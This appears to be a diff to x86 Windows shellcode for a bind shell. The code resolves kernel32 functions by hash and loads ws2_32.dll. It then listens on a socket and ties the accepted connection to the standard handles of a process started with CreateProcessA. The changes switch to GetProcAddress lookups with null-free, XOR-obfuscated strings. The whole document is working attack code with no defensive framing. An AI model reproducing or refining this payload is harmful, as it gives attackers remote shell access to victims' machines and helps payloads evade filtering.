@@ -149,20 +149,26 @@ main:
 
 ; -- kernel32.dll (peb) --------------------------------------------
 
-    ; LoadLibraryA  [ebp-0x28]
-    mov  eax, 0xec0e4e8e
+    ; GetProcAddress  [ebp-0x28]
+    mov  eax, 0x7d0cfdab
+    xor  eax, 0x01010101
     call resolve_export_by_hash
     mov  [ebp-0x28], eax
 
-    ; CreateProcessA  [ebp-0x40]
+    ; LoadLibraryA  [ebp-0x2c]
+    mov  eax, 0xec0e4e8e
+    call resolve_export_by_hash
+    mov  [ebp-0x2c], eax
+
+    ; CreateProcessA  [ebp-0x44]
     mov  eax, 0x16b3fe72
     call resolve_export_by_hash
-    mov  [ebp-0x40], eax
+    mov  [ebp-0x44], eax
 
-    ; ExitProcess  [ebp-0x44]
+    ; ExitProcess  [ebp-0x48]
     mov  eax, 0x73e2d87e
     call resolve_export_by_hash
-    mov  [ebp-0x44], eax
+    mov  [ebp-0x48], eax
 
 ; -- Loading ws2_32.dll via LoadLibraryA --
 
@@ -175,43 +181,90 @@ main:
     push 0x5f327377
     mov  esi, esp        ; ESI = "ws2_32.dll"
     push esi                    ; lpLibFileName = &ws2_32.dll
-    call dword ptr [ebp-0x28]
+    call dword ptr [ebp-0x2c]
     mov  [ebp-0x24], eax
     ; ws2_32.dll base
     add  esp, 0x0c
     ; pop string from stack
 
-    mov  ebx, [ebp-0x24]
-    call get_export_directory
-    call get_export_tables
-    call save_export_context
+; -- ws2_32.dll (GetProcAddress) -----------------------------------
 
-; -- ws2_32.dll (LoadLibraryA) -------------------------------------
+    ; WSAStartup  [ebp-0x30]
+; emit_push: "WSAStartup" (null-safe)
+; ESP = pointer to "WSAStartup\0" after pushes
 
-    ; WSAStartup  [ebp-0x2c]
-    mov  eax, 0x3bfcedcb
-    call resolve_export_by_hash
-    mov  [ebp-0x2c], eax
-
-    ; WSASocketA  [ebp-0x30]
-    mov  eax, 0xadf509d9
-    call resolve_export_by_hash
+    push 0x01017174
+    xor  dword ptr [esp], 0x01010101
+    push 0x74726174
+    push 0x53415357
+    mov  esi, esp        ; ESI = "WSAStartup"
+    push esi                    ; lpProcName
+    mov  eax, [ebp-0x24]
+    push eax                    ; hModule = ws2_32.dll
+    call dword ptr [ebp-0x28]
     mov  [ebp-0x30], eax
+    add  esp, 0x0c
 
-    ; bind  [ebp-0x34]
-    mov  eax, 0xc7701aa4
-    call resolve_export_by_hash
+    ; WSASocketA  [ebp-0x34]
+; emit_push: "WSASocketA" (null-safe)
+; ESP = pointer to "WSASocketA\0" after pushes
+
+    push 0x01014075
+    xor  dword ptr [esp], 0x01010101
+    push 0x656b636f
+    push 0x53415357
+    mov  esi, esp        ; ESI = "WSASocketA"
+    push esi                    ; lpProcName
+    mov  eax, [ebp-0x24]
+    push eax                    ; hModule = ws2_32.dll
+    call dword ptr [ebp-0x28]
     mov  [ebp-0x34], eax
+    add  esp, 0x0c
 
-    ; listen  [ebp-0x38]
-    mov  eax, 0xe92eada4
-    call resolve_export_by_hash
+    ; bind  [ebp-0x38]
+; emit_push: "bind" (null-safe)
+; ESP = pointer to "bind\0" after pushes
+
+    xor  eax, eax
+    push eax
+    push 0x646e6962
+    mov  esi, esp        ; ESI = "bind"
+    push esi                    ; lpProcName
+    mov  eax, [ebp-0x24]
+    push eax                    ; hModule = ws2_32.dll
+    call dword ptr [ebp-0x28]
     mov  [ebp-0x38], eax
+    add  esp, 0x08
 
-    ; accept  [ebp-0x3c]
-    mov  eax, 0x498649e5
-    call resolve_export_by_hash
+    ; listen  [ebp-0x3c]
+; emit_push: "listen" (null-safe)
+; ESP = pointer to "listen\0" after pushes
+
+    push 0x01016f64
+    xor  dword ptr [esp], 0x01010101
+    push 0x7473696c
+    mov  esi, esp        ; ESI = "listen"
+    push esi                    ; lpProcName
+    mov  eax, [ebp-0x24]
+    push eax                    ; hModule = ws2_32.dll
+    call dword ptr [ebp-0x28]
     mov  [ebp-0x3c], eax
+    add  esp, 0x08
+
+    ; accept  [ebp-0x40]
+; emit_push: "accept" (null-safe)
+; ESP = pointer to "accept\0" after pushes
+
+    push 0x01017571
+    xor  dword ptr [esp], 0x01010101
+    push 0x65636361
+    mov  esi, esp        ; ESI = "accept"
+    push esi                    ; lpProcName
+    mov  eax, [ebp-0x24]
+    push eax                    ; hModule = ws2_32.dll
+    call dword ptr [ebp-0x28]
+    mov  [ebp-0x40], eax
+    add  esp, 0x08
 
 ; -- String Construction --
 
@@ -288,7 +341,7 @@ wf_success:
     ; ExitProcess(uExitCode)
     xor  eax, eax
     push eax                      ; uExitCode
-    call dword ptr [ebp-0x44]
+    call dword ptr [ebp-0x48]
 wf_hang_0:
     jmp  wf_hang_0
 
@@ -298,7 +351,7 @@ wf_fail:
     mov  eax, 0x01010103
     xor  eax, 0x01010102
     push eax                      ; uExitCode
-    call dword ptr [ebp-0x44]
+    call dword ptr [ebp-0x48]
 wf_hang_1:
     jmp  wf_hang_1
 
@@ -313,10 +366,10 @@ wf_entry:
     mov  eax, 0x01010303
     xor  eax, 0x01010101
     push eax                      ; wVersionRequested
-    call dword ptr [ebp-0x2c]
-    mov  [ebp-0x48], eax
+    call dword ptr [ebp-0x30]
+    mov  [ebp-0x4c], eax
     ; -> wsa_ret
-    mov  eax, [ebp-0x48]
+    mov  eax, [ebp-0x4c]
     test eax, eax
     jz   wf_create_socket
     jmp  wf_fail
@@ -339,10 +392,10 @@ wf_create_socket:
     mov  eax, 0x01010103
     xor  eax, 0x01010101
     push eax                      ; af
-    call dword ptr [ebp-0x30]
-    mov  [ebp-0x4c], eax
+    call dword ptr [ebp-0x34]
+    mov  [ebp-0x50], eax
     ; -> listen_socket
-    mov  eax, [ebp-0x4c]
+    mov  eax, [ebp-0x50]
     mov  ecx, 0xffffffff
     cmp  eax, ecx
     jne  wf_bind_socket
@@ -374,12 +427,12 @@ wf_bind_socket:
     push eax                      ; namelen
     lea  eax, [ebp-0x2a0]
     push eax                      ; addr
-    mov  eax, [ebp-0x4c]
-    push eax                      ; s
-    call dword ptr [ebp-0x34]
-    mov  [ebp-0x50], eax
-    ; -> bind_ret
     mov  eax, [ebp-0x50]
+    push eax                      ; s
+    call dword ptr [ebp-0x38]
+    mov  [ebp-0x54], eax
+    ; -> bind_ret
+    mov  eax, [ebp-0x54]
     test eax, eax
     jz   wf_listen_socket_block
     jmp  wf_fail
@@ -390,12 +443,12 @@ wf_listen_socket_block:
     mov  eax, 0x01010103
     xor  eax, 0x01010102
     push eax                      ; backlog
-    mov  eax, [ebp-0x4c]
+    mov  eax, [ebp-0x50]
     push eax                      ; s
-    call dword ptr [ebp-0x38]
-    mov  [ebp-0x54], eax
+    call dword ptr [ebp-0x3c]
+    mov  [ebp-0x58], eax
     ; -> listen_ret
-    mov  eax, [ebp-0x54]
+    mov  eax, [ebp-0x58]
     test eax, eax
     jz   wf_accept_conn
     jmp  wf_fail
@@ -407,12 +460,12 @@ wf_accept_conn:
     push eax                      ; addrlen
     xor  eax, eax
     push eax                      ; addr
-    mov  eax, [ebp-0x4c]
+    mov  eax, [ebp-0x50]
     push eax                      ; s
-    call dword ptr [ebp-0x3c]
-    mov  [ebp-0x58], eax
+    call dword ptr [ebp-0x40]
+    mov  [ebp-0x5c], eax
     ; -> client_socket
-    mov  eax, [ebp-0x58]
+    mov  eax, [ebp-0x5c]
     mov  ecx, 0xffffffff
     cmp  eax, ecx
     jne  wf_setup_process
@@ -437,13 +490,13 @@ wf_zero_si:
     xor  eax, 0x01010201
     mov  [ebp-0x2b8], eax
     ; si.hStdInput
-    mov  eax, [ebp-0x58]
+    mov  eax, [ebp-0x5c]
     mov  [ebp-0x2ac], eax
     ; si.hStdOutput
-    mov  eax, [ebp-0x58]
+    mov  eax, [ebp-0x5c]
     mov  [ebp-0x2a8], eax
     ; si.hStdError
-    mov  eax, [ebp-0x58]
+    mov  eax, [ebp-0x5c]
     mov  [ebp-0x2a4], eax
     ; zero pi (PROCESS_INFORMATION, 0x10 bytes)
     xor  eax, eax
@@ -475,10 +528,10 @@ wf_zero_si:
     push eax                      ; lpCommandLine
     xor  eax, eax
     push eax                      ; lpApplicationName
-    call dword ptr [ebp-0x40]
-    mov  [ebp-0x5c], eax
+    call dword ptr [ebp-0x44]
+    mov  [ebp-0x60], eax
     ; -> cpa_ret
-    mov  eax, [ebp-0x5c]
+    mov  eax, [ebp-0x60]
     test eax, eax
     jnz  wf_success
     jmp  wf_fail
